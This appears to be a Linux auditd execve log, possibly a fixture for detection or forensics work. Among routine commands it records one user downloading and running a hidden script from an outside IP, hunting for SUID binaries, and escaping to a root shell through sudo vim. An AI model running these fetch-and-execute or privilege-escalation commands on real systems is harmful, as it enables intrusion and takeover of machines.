+type=SYSCALL msg=audit(1807690950.272:1087): arch=c000003e syscall=59 success=yes exit=0 ppid=1448 pid=5146 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690950.272:1087): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690966.887:1088): arch=c000003e syscall=59 success=yes exit=0 ppid=2118 pid=6933 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690966.887:1088): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807690996.408:1089): arch=c000003e syscall=59 success=yes exit=0 ppid=2885 pid=8860 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807690996.408:1089): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807691025.048:1090): arch=c000003e syscall=59 success=yes exit=0 ppid=2319 pid=7082 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691025.048:1090): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807691053.812:1091): arch=c000003e syscall=59 success=yes exit=0 ppid=1832 pid=7047 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="grep" exe="/usr/bin/grep" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691053.812:1091): argc=3 a0="grep" a1="error" a2="/var/log/syslog"
+type=SYSCALL msg=audit(1807691063.294:1092): arch=c000003e syscall=59 success=yes exit=0 ppid=933 pid=6216 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691063.294:1092): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807691084.960:1093): arch=c000003e syscall=59 success=yes exit=0 ppid=2901 pid=8977 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691084.960:1093): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807691093.962:1094): arch=c000003e syscall=59 success=yes exit=0 ppid=2731 pid=8817 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691093.962:1094): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807691100.266:1095): arch=c000003e syscall=59 success=yes exit=0 ppid=2829 pid=8073 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691100.266:1095): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807691128.027:1096): arch=c000003e syscall=59 success=yes exit=0 ppid=2855 pid=8286 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691128.027:1096): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807691142.127:1097): arch=c000003e syscall=59 success=yes exit=0 ppid=2177 pid=4905 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="systemctl" exe="/usr/bin/systemctl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691142.127:1097): argc=3 a0="systemctl" a1="status" a2="nginx"
+type=SYSCALL msg=audit(1807691153.034:1098): arch=c000003e syscall=59 success=yes exit=0 ppid=2476 pid=4853 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="df" exe="/usr/bin/df" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691153.034:1098): argc=2 a0="df" a1="-h"
+type=SYSCALL msg=audit(1807691157.179:1099): arch=c000003e syscall=59 success=yes exit=0 ppid=1984 pid=6226 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691157.179:1099): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807691184.451:1100): arch=c000003e syscall=59 success=yes exit=0 ppid=1931 pid=7427 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691184.451:1100): argc=3 a0="ls" a1="-la" a2="/var/log"
+type=SYSCALL msg=audit(1807691199.572:1101): arch=c000003e syscall=59 success=yes exit=0 ppid=2944 pid=5989 auid=1002 uid=1002 gid=1002 euid=1002 tty=pts0 comm="curl" exe="/usr/bin/curl" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691199.572:1101): argc=5 a0="curl" a1="-s" a2="-o" a3="/tmp/.u.sh" a4="http://203.0.113.45/update.sh"
+type=SYSCALL msg=audit(1807691202.019:1102): arch=c000003e syscall=59 success=yes exit=0 ppid=1269 pid=4800 auid=1002 uid=1002 gid=1002 euid=1002 tty=pts0 comm="chmod" exe="/usr/bin/chmod" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691202.019:1102): argc=3 a0="chmod" a1="+x" a2="/tmp/.u.sh"
+type=SYSCALL msg=audit(1807691203.257:1103): arch=c000003e syscall=59 success=yes exit=0 ppid=1015 pid=4299 auid=1002 uid=1002 gid=1002 euid=1002 tty=pts0 comm="bash" exe="/usr/bin/bash" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691203.257:1103): argc=2 a0="bash" a1="/tmp/.u.sh"
+type=SYSCALL msg=audit(1807691223.593:1104): arch=c000003e syscall=59 success=yes exit=0 ppid=2917 pid=3422 auid=1002 uid=0 gid=0 euid=0 tty=pts0 comm="sudo" exe="/usr/bin/sudo" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691223.593:1104): argc=7 a0="sudo" a1="find" a2="/" a3="-perm" a4="-4000" a5="-type" a6="f"
+type=SYSCALL msg=audit(1807691239.447:1105): arch=c000003e syscall=59 success=yes exit=0 ppid=1918 pid=7826 auid=1002 uid=1002 gid=1002 euid=1002 tty=pts0 comm="crontab" exe="/usr/bin/crontab" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691239.447:1105): argc=2 a0="crontab" a1="-l"
+type=SYSCALL msg=audit(1807691258.268:1106): arch=c000003e syscall=59 success=yes exit=0 ppid=2664 pid=7044 auid=1002 uid=0 gid=0 euid=0 tty=pts0 comm="sudo" exe="/usr/bin/sudo" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691258.268:1106): argc=4 a0="sudo" a1="/usr/bin/vim" a2="-c" a3=":!/bin/sh"
+type=SYSCALL msg=audit(1807691269.105:1107): arch=c000003e syscall=59 success=yes exit=0 ppid=1616 pid=7312 auid=1002 uid=0 gid=0 euid=0 tty=pts0 comm="sh" exe="/bin/sh" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691269.105:1107): argc=1 a0="sh"
+type=SYSCALL msg=audit(1807691287.369:1108): arch=c000003e syscall=59 success=yes exit=0 ppid=1884 pid=5846 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691287.369:1108): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691314.493:1109): arch=c000003e syscall=59 success=yes exit=0 ppid=2306 pid=7437 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691314.493:1109): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691341.838:1110): arch=c000003e syscall=59 success=yes exit=0 ppid=1686 pid=8531 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691341.838:1110): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691349.477:1111): arch=c000003e syscall=59 success=yes exit=0 ppid=1898 pid=6112 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691349.477:1111): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691351.876:1112): arch=c000003e syscall=59 success=yes exit=0 ppid=2934 pid=4604 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691351.876:1112): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691381.308:1113): arch=c000003e syscall=59 success=yes exit=0 ppid=1334 pid=5152 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691381.308:1113): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691382.539:1114): arch=c000003e syscall=59 success=yes exit=0 ppid=988 pid=4697 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691382.539:1114): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691387.103:1115): arch=c000003e syscall=59 success=yes exit=0 ppid=1557 pid=6965 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691387.103:1115): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691394.012:1116): arch=c000003e syscall=59 success=yes exit=0 ppid=2587 pid=6264 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691394.012:1116): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691397.159:1117): arch=c000003e syscall=59 success=yes exit=0 ppid=1144 pid=5866 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691397.159:1117): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691405.318:1118): arch=c000003e syscall=59 success=yes exit=0 ppid=2871 pid=7524 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691405.318:1118): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691426.910:1119): arch=c000003e syscall=59 success=yes exit=0 ppid=2262 pid=5190 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691426.910:1119): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691442.266:1120): arch=c000003e syscall=59 success=yes exit=0 ppid=2030 pid=8704 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691442.266:1120): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691470.721:1121): arch=c000003e syscall=59 success=yes exit=0 ppid=2239 pid=5534 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691470.721:1121): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691496.194:1122): arch=c000003e syscall=59 success=yes exit=0 ppid=1204 pid=5591 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691496.194:1122): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691504.311:1123): arch=c000003e syscall=59 success=yes exit=0 ppid=1595 pid=8623 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691504.311:1123): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691506.187:1124): arch=c000003e syscall=59 success=yes exit=0 ppid=2285 pid=7857 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691506.187:1124): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691515.544:1125): arch=c000003e syscall=59 success=yes exit=0 ppid=1093 pid=3554 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691515.544:1125): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691518.976:1126): arch=c000003e syscall=59 success=yes exit=0 ppid=1444 pid=4581 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691518.976:1126): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691531.396:1127): arch=c000003e syscall=59 success=yes exit=0 ppid=1178 pid=5378 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691531.396:1127): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691531.855:1128): arch=c000003e syscall=59 success=yes exit=0 ppid=1914 pid=4111 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691531.855:1128): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691545.797:1129): arch=c000003e syscall=59 success=yes exit=0 ppid=2488 pid=6528 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691545.797:1129): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691555.899:1130): arch=c000003e syscall=59 success=yes exit=0 ppid=2433 pid=4714 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691555.899:1130): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691572.404:1131): arch=c000003e syscall=59 success=yes exit=0 ppid=1449 pid=7468 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691572.404:1131): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691599.658:1132): arch=c000003e syscall=59 success=yes exit=0 ppid=966 pid=7373 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691599.658:1132): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691627.897:1133): arch=c000003e syscall=59 success=yes exit=0 ppid=1647 pid=5926 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691627.897:1133): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691653.724:1134): arch=c000003e syscall=59 success=yes exit=0 ppid=1370 pid=6771 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691653.724:1134): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691679.083:1135): arch=c000003e syscall=59 success=yes exit=0 ppid=1683 pid=8416 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691679.083:1135): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691702.033:1136): arch=c000003e syscall=59 success=yes exit=0 ppid=920 pid=8939 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691702.033:1136): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691723.487:1137): arch=c000003e syscall=59 success=yes exit=0 ppid=2696 pid=6547 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691723.487:1137): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691748.389:1138): arch=c000003e syscall=59 success=yes exit=0 ppid=2078 pid=4480 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691748.389:1138): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691752.262:1139): arch=c000003e syscall=59 success=yes exit=0 ppid=1798 pid=4812 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691752.262:1139): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691781.303:1140): arch=c000003e syscall=59 success=yes exit=0 ppid=2576 pid=8902 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691781.303:1140): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691809.266:1141): arch=c000003e syscall=59 success=yes exit=0 ppid=1826 pid=8418 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691809.266:1141): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691825.070:1142): arch=c000003e syscall=59 success=yes exit=0 ppid=1466 pid=7477 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691825.070:1142): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691851.305:1143): arch=c000003e syscall=59 success=yes exit=0 ppid=2962 pid=8211 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691851.305:1143): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691860.250:1144): arch=c000003e syscall=59 success=yes exit=0 ppid=2697 pid=5106 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691860.250:1144): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691886.853:1145): arch=c000003e syscall=59 success=yes exit=0 ppid=2346 pid=3723 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691886.853:1145): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691907.550:1146): arch=c000003e syscall=59 success=yes exit=0 ppid=1019 pid=7300 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691907.550:1146): argc=2 a0="ls" a1="/opt/app"
+type=SYSCALL msg=audit(1807691912.398:1147): arch=c000003e syscall=59 success=yes exit=0 ppid=1695 pid=5078 auid=1001 uid=1001 gid=1001 euid=1001 tty=pts0 comm="ls" exe="/usr/bin/ls" key="exec" hostname=srv-app-07
+type=EXECVE msg=audit(1807691912.398:1147): argc=2 a0="ls" a1="/opt/app"
